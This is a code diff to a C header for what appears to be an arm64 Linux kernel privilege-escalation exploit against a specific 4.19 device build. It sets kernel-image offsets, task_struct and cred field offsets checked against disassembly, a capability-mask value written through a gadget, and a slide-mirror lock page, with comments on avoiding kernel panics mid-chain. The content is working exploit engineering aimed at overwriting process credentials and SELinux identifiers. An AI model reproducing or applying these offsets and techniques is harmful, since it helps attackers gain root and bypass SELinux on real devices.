@@ -177,7 +177,11 @@
 #define SLIDE_INIT_CRED_IMAGE 0xffffff800a4d60d0ULL
 /* task_struct: real_cred then cred */
 #define CHAIN_REAL_CRED_OFF 0x7f0ULL
-#define CHAIN_CRED_OFF 0x7f8ULL
+/* The gadget stores an address, so a capability mask can only be written as
+ * the low 38 bits of a writable VA. PAGE_OFFSET 0xffffffc000000000 is
+ * 0 mod 2^38, so this linear-map address yields caps 0..31 and both its
+ * own store and the W2 side-store (value+8) stay inside the 16 GB map. */
+#define CAPS_VALUE_VA 0xffffffc0ffffffffULL
 #define SLIDE_INIT_TASK_IMAGE (KIMAGE_TEXT_BASE + SLIDE_INIT_TASK_OFF)
 #define SLIDE_ROOT_TASK_GROUP_IMAGE (KIMAGE_TEXT_BASE + SLIDE_ROOT_TASK_GROUP_OFF)
 #define SLIDE_SYSCTL_BOOTID_IMAGE (KIMAGE_TEXT_BASE + SLIDE_SYSCTL_BOOTID_OFF)
@@ -194,11 +198,12 @@
  * VA directly: the earlier alias indirection was what made the first
  * device runs deref unmapped memory and panic at the slide child. */
 #define SLIDE_MIRROR_MODE 1
-#define SLIDE_MIRROR_LOCK_OFF 0x03d80000ULL            /* [A] .bss gap
- *   0x3b46ef0..0x402f638 has no symbols (nm), so this page is zeroed and
- *   +-2MB of slide error still lands in zeroed .bss. The old 0x4070000 sat
- *   0xCA00C below the .bss end: a -2MB slide error walked the mirror off
- *   the mapping and the walk's first trylock faulted. */
+#define SLIDE_MIRROR_LOCK_OFF 0x04080000ULL            /* [device] first page
+ *   of the .bss tail that a read confirmed zero (boot_id served 0 for
+ *   qword0). The older 0x3d80000 page read back 0xffffffff00000000, i.e.
+ *   the region is NOT uniformly zero. Pages idx 0..15 must still be
+ *   verified per boot (GHOSTLOCK_MIRROR / a read) before a chain uses
+ *   them; a non-zero waiters root panics inside rb_insert_color_cached. */
 #define SLIDE_MIRROR_LOCK_IMAGE (KIMAGE_TEXT_BASE + SLIDE_MIRROR_LOCK_OFF)
 #define SLIDE_MIRROR_LOCK SLIDE_MIRROR_LOCK_IMAGE      /* [probe] slide=0: raw image VA */
 
@@ -278,6 +283,15 @@
 #define CRED_SECUREBITS_OFF 36
 #define CRED_CAPS_OFF 40
 #define CRED_SECURITY_OFF 120
+/* binary-verified for the shipped build:
+ *   cap_capable             ldr x9,[x0,#0x88] (user_ns) / ldr w8,[x8,#0x38]
+ *   selinux_cred_getsecid   ldr x8,[x0,#0x78] (security, sid at +4)
+ *   __arm64_sys_getuid      ldr x8,[x8,#0x7f8] (task->cred), uid at +4
+ *   euid 20, fsuid 28.
+ * CRED_CAPS_OFF above is cap_inheritable (0x28); the effective set that
+ * capable() consults is 0x38. */
+#define CRED_CAP_EFF_OFF 56
+#define CHAIN_CRED_OFF 0x7f8ULL
 #define SELINUX_CRED_BLOB_OFF 0                         /* 4.19: direct task_security_struct* */
 #define SELINUX_CRED_OSID_OFF 0
 #define SELINUX_CRED_SID_OFF 4
